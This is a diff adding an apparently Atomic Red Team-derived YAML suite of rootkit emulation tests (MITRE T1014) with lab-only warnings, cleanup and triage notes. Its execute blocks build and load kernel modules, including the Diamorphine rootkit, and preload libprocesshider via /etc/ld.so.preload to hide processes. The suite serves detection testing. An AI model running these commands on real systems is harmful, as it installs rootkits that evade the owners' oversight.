@@ -1,0 +1,295 @@
+attack_technique: T1014
+display_name: Rootkit
+tactics:
+  - stealth
+description: |
+  Adversaries hide processes, files, network connections and their own code with rootkits: kernel modules that hook the kernel (Diamorphine and many others) or user-land libraries preloaded into every process through /etc/ld.so.preload (libprocesshider). These tests load real rootkits, so run them only on disposable lab VMs.
+defenses:
+  - Secure Boot and kernel lockdown, so only signed modules load.
+  - Monitoring module loads and /etc/ld.so.preload, and comparing /proc with what tools report.
+tests:
+  - id: ff5e632c-2de8-417d-ad03-7a4f54836bc4
+    name: Kernel module loaded with insmod
+    description: Builds ART's minimal kernel module (it only logs a line) and loads it with insmod, the first step
+      of any loadable-module rootkit.
+    source:
+      type: art
+      art_guid: dfb50072-e45a-4c75-a17e-a484809c8553
+      art_name: Loadable Kernel Module based Rootkit
+      changes: 'Run only on a disposable lab VM: a kernel module runs with full kernel privileges, and Secure Boot
+        or kernel lockdown refuses unsigned modules, which shows the defence works; the source comes from the hash-pinned
+        manifest and is built in a private temporary folder (ART installs make and gcc with apt); success checks the
+        module is loaded; cleanup unloads it, removes the build and is verified.'
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: art-t1014-c
+      - tool: art-t1014-makefile
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: '[ -d "/lib/modules/$(uname -r)/build" ] && command -v make >/dev/null 2>&1 && command -v gcc >/dev/null
+          2>&1'
+        shell: sh
+        description: Kernel headers for the running kernel, make and gcc are installed
+      - check: '! lsmod | grep -q ''^T1014 '''
+        shell: sh
+        description: The T1014 module is not loaded
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1014"
+        rm -rf "$d"; mkdir -p "$d" && chmod 700 "$d" || exit 1
+        cp "#{tool:art-t1014-c}" "$d/T1014.c" && cp "#{tool:art-t1014-makefile}" "$d/Makefile" || exit 1
+        make -C "$d" >/dev/null || exit 1
+        insmod "$d/T1014.ko" || exit 1
+        lsmod | grep -q "^T1014 " || exit 1
+    success_criteria: The module is loaded.
+    cleanup:
+      shell: sh
+      command: |
+        rmmod T1014 2>/dev/null
+        rm -rf "${TMPDIR:-/tmp}/simtest-T1014"
+        true
+      verify: '! lsmod | grep -q ''^T1014 '' && [ ! -e "${TMPDIR:-/tmp}/simtest-T1014" ]'
+    analyst_notes:
+      triage: Kernel module loads (insmod, modprobe; auditd init_module/finit_module syscalls; dmesg 'loading out-of-tree
+        module taints kernel'), modules hidden from lsmod, new .ko files under /lib/modules, and /etc/ld.so.preload
+        entries that preload libraries into every process.
+      false_positives: Driver installs (DKMS, VirtualBox, NVIDIA) load out-of-tree modules; unsigned modules built
+        on the host and new ld.so.preload entries are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1014/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1014/T1014.yaml
+
+  - id: 08c25784-62e4-42aa-b372-a19cc82a1ea2
+    name: Kernel module installed under /lib/modules and loaded with modprobe
+    description: Builds ART's minimal kernel module, installs it under /lib/modules/<kernel>, runs depmod and loads
+      it with modprobe, which is how a rootkit survives reboots.
+    source:
+      type: art
+      art_guid: 75483ef8-f10f-444a-bf02-62eb0e48db6f
+      art_name: Loadable Kernel Module based Rootkit
+      changes: 'Run only on a disposable lab VM: a kernel module runs with full kernel privileges, and Secure Boot
+        or kernel lockdown refuses unsigned modules, which shows the defence works; the module file must not exist
+        beforehand; success checks the module is loaded; cleanup unloads it, deletes it from /lib/modules, reruns
+        depmod and is verified.'
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: art-t1014-c
+      - tool: art-t1014-makefile
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: '[ -d "/lib/modules/$(uname -r)/build" ] && command -v make >/dev/null 2>&1 && command -v gcc >/dev/null
+          2>&1'
+        shell: sh
+        description: Kernel headers for the running kernel, make and gcc are installed
+      - check: '[ ! -e "/lib/modules/$(uname -r)/T1014.ko" ] && ! lsmod | grep -q "^T1014 "'
+        shell: sh
+        description: No T1014 module is installed or loaded
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1014"
+        rm -rf "$d"; mkdir -p "$d" && chmod 700 "$d" || exit 1
+        cp "#{tool:art-t1014-c}" "$d/T1014.c" && cp "#{tool:art-t1014-makefile}" "$d/Makefile" || exit 1
+        make -C "$d" >/dev/null || exit 1
+        cp "$d/T1014.ko" "/lib/modules/$(uname -r)/T1014.ko" || exit 1
+        depmod -a
+        modprobe T1014 || exit 1
+        lsmod | grep -q "^T1014 " || exit 1
+    success_criteria: The module is loaded through modprobe.
+    cleanup:
+      shell: sh
+      command: |
+        modprobe -r T1014 2>/dev/null
+        rm -f "/lib/modules/$(uname -r)/T1014.ko"
+        depmod -a
+        rm -rf "${TMPDIR:-/tmp}/simtest-T1014"
+        true
+      verify: '! lsmod | grep -q "^T1014 " && [ ! -e "/lib/modules/$(uname -r)/T1014.ko" ] && [ ! -e "${TMPDIR:-/tmp}/simtest-T1014"
+        ]'
+    analyst_notes:
+      triage: Kernel module loads (insmod, modprobe; auditd init_module/finit_module syscalls; dmesg 'loading out-of-tree
+        module taints kernel'), modules hidden from lsmod, new .ko files under /lib/modules, and /etc/ld.so.preload
+        entries that preload libraries into every process.
+      false_positives: Driver installs (DKMS, VirtualBox, NVIDIA) load out-of-tree modules; unsigned modules built
+        on the host and new ld.so.preload entries are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1014/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1014/T1014.yaml
+
+  - id: da2d08c5-b689-4b4e-81ce-3a0c9984191a
+    name: Process hidden with an /etc/ld.so.preload library (libprocesshider)
+    description: Builds libprocesshider, adds it to /etc/ld.so.preload so every program loads it, and starts a copy
+      of ping named evil_script.py, which the library hides from ps and pgrep.
+    source:
+      type: art
+      art_guid: 1338bf0c-fd0c-48c0-9e65-329f18e2c0d3
+      art_name: dynamic-linker based rootkit (libprocesshider)
+      changes: libprocesshider comes from the hash-pinned manifest at the commit ART uses and is built in a private
+        folder; /etc/ld.so.preload affects every process on the host while the test runs, so it is saved first and
+        put back byte for byte (ART deletes matching lines with sed); the library and evil_script.py must not exist
+        beforehand; success checks the process runs but pgrep cannot see it; cleanup stops it, restores the file,
+        removes the library and copy, and is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      library_path:
+        description: Where to install the library.
+        type: string
+        default: /usr/local/lib/libprocesshider.so
+    dependencies:
+      - tool: libprocesshider
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: command -v make >/dev/null 2>&1 && command -v gcc >/dev/null 2>&1 && command -v unzip >/dev/null 2>&1
+          && [ -x /usr/bin/ping ]
+        shell: sh
+        description: make, gcc, unzip and ping are installed
+      - check: '[ ! -e #{library_path} ] && [ ! -e /usr/local/bin/evil_script.py ]'
+        shell: sh
+        description: The library and evil_script.py do not already exist
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1014"
+        rm -rf "$d"; mkdir -p "$d" && chmod 700 "$d" || exit 1
+        unzip -q "#{tool:libprocesshider}" -d "$d" || exit 1
+        make -C "$d"/libprocesshider-* >/dev/null || exit 1
+        cp "$d"/libprocesshider-*/libprocesshider.so #{library_path} || exit 1
+        cp /usr/bin/ping /usr/local/bin/evil_script.py || exit 1
+        if [ -e /etc/ld.so.preload ]; then cp -p /etc/ld.so.preload "$d/ld.so.preload.bak"; else : > "$d/ld.so.preload.absent"; fi
+        echo #{library_path} >> /etc/ld.so.preload
+        /usr/local/bin/evil_script.py localhost -c 30 >/dev/null 2>&1 &
+        echo $! > "$d/pid"
+        sleep 2
+        if pgrep -f evil_script.py >/dev/null; then echo "process still visible"; exit 1; fi
+        [ -d "/proc/$(cat "$d/pid")" ] || exit 1
+        echo "process hidden from pgrep"
+    success_criteria: The process runs but is hidden from pgrep.
+    cleanup:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1014"
+        [ -f "$d/pid" ] && kill "$(cat "$d/pid")" 2>/dev/null
+        if [ -e "$d/ld.so.preload.bak" ]; then cat "$d/ld.so.preload.bak" > /etc/ld.so.preload; elif [ -e "$d/ld.so.preload.absent" ]; then rm -f /etc/ld.so.preload; else sed -i "\:^#{library_path}$:d" /etc/ld.so.preload 2>/dev/null; fi
+        rm -f #{library_path} /usr/local/bin/evil_script.py
+        rm -rf "$d"
+        true
+      verify: '! grep -qs "#{library_path}" /etc/ld.so.preload && [ ! -e #{library_path} ] && [ ! -e /usr/local/bin/evil_script.py
+        ] && [ ! -e "${TMPDIR:-/tmp}/simtest-T1014" ]'
+    analyst_notes:
+      triage: Kernel module loads (insmod, modprobe; auditd init_module/finit_module syscalls; dmesg 'loading out-of-tree
+        module taints kernel'), modules hidden from lsmod, new .ko files under /lib/modules, and /etc/ld.so.preload
+        entries that preload libraries into every process.
+      false_positives: Driver installs (DKMS, VirtualBox, NVIDIA) load out-of-tree modules; unsigned modules built
+        on the host and new ld.so.preload entries are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1014/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1014/T1014.yaml
+
+  - id: 7833f6f0-2791-47f3-ab32-34d7a66d2736
+    name: Process hidden by the Diamorphine kernel rootkit
+    description: Builds and loads the Diamorphine LKM rootkit, starts ping and sends it signal 31, which Diamorphine
+      intercepts to hide the process from ps.
+    source:
+      type: art
+      art_guid: 0b996469-48c6-46e2-8155-a17f8b6c2247
+      art_name: Loadable Kernel Module based Rootkit (Diamorphine)
+      changes: 'Run only on a disposable lab VM: a kernel module runs with full kernel privileges, and Secure Boot
+        or kernel lockdown refuses unsigned modules, which shows the defence works; Diamorphine comes from the hash-pinned
+        manifest at the commit ART uses and is built in a private folder (ART builds in /tmp/atomic); the module must
+        not be installed beforehand; success checks the process is hidden; cleanup makes the module visible again
+        (signal 63), unloads it, deletes it from /lib/modules, stops ping and is verified.'
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: diamorphine
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: '[ -d "/lib/modules/$(uname -r)/build" ] && command -v make >/dev/null 2>&1 && command -v gcc >/dev/null
+          2>&1'
+        shell: sh
+        description: Kernel headers for the running kernel, make and gcc are installed
+      - check: command -v unzip >/dev/null 2>&1 && [ ! -e "/lib/modules/$(uname -r)/diamorphine.ko" ]
+        shell: sh
+        description: unzip is installed and Diamorphine is not already installed
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1014"
+        rm -rf "$d"; mkdir -p "$d" && chmod 700 "$d" || exit 1
+        unzip -q "#{tool:diamorphine}" -d "$d" || exit 1
+        make -C "$d"/Diamorphine-* >/dev/null || exit 1
+        cp "$d"/Diamorphine-*/diamorphine.ko "/lib/modules/$(uname -r)/" || exit 1
+        depmod -a
+        modprobe diamorphine || exit 1
+        ping -c 30 localhost >/dev/null 2>&1 &
+        TARGETPID=$!
+        echo $TARGETPID > "$d/pid"
+        ps -p $TARGETPID >/dev/null || exit 1
+        kill -31 $TARGETPID
+        if ps -p $TARGETPID >/dev/null; then echo "process still visible"; exit 1; fi
+        echo "process $TARGETPID hidden"
+    success_criteria: The process is hidden from ps.
+    cleanup:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1014"
+        kill -63 1 2>/dev/null
+        modprobe -r diamorphine 2>/dev/null
+        [ -f "$d/pid" ] && kill "$(cat "$d/pid")" 2>/dev/null
+        rm -f "/lib/modules/$(uname -r)/diamorphine.ko"
+        depmod -a
+        rm -rf "$d"
+        true
+      verify: '! lsmod | grep -q "^diamorphine " && [ ! -e "/lib/modules/$(uname -r)/diamorphine.ko" ] && [ ! -e "${TMPDIR:-/tmp}/simtest-T1014"
+        ]'
+    analyst_notes:
+      triage: Kernel module loads (insmod, modprobe; auditd init_module/finit_module syscalls; dmesg 'loading out-of-tree
+        module taints kernel'), modules hidden from lsmod, new .ko files under /lib/modules, and /etc/ld.so.preload
+        entries that preload libraries into every process. Diamorphine hides itself from lsmod until it receives signal
+        63.
+      false_positives: Driver installs (DKMS, VirtualBox, NVIDIA) load out-of-tree modules; unsigned modules built
+        on the host and new ld.so.preload entries are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1014/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1014/T1014.yaml
+      - https://github.com/m0nad/Diamorphine
